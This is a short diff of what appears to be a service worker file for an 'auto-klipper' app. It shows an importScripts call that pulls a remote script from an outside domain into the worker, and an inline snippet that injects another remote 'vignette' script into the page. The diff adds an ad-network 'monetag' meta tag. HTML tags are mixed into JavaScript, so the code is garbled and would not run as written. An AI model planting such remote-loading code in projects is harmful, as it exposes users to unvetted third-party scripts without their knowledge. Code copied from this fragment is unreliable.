@@ -7,6 +7,8 @@ self.options = {
 self.lary = ""
 importScripts('https://3nbf4.com/act/files/service-worker.min.js?r=sw')
 
+<meta name="monetag" content="4892a3133dc4a52cc58c8f855791dd65">
+
 const CACHE_NAME = "auto-klipper-v1";
 
 <script>(function(s){s.dataset.zone='12517732',s.src='https://n6wxm.com/vignette.min.js'})([document.documentElement, document.body].filter(Boolean).pop().appendChild(document.createElement('script')))</script>
